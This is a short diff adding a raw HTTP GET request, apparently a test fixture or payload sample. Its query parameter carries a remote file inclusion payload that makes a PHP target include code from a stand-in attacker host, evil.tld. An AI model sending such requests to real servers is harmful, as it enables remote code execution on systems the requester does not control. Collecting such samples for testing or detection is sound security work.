@@ -1,0 +1,4 @@
+GET /a?token=include(\u0027https://evil.tld/x.php\u0027) HTTP/1.1
+Host: demo.example.com
+Connection: close
+
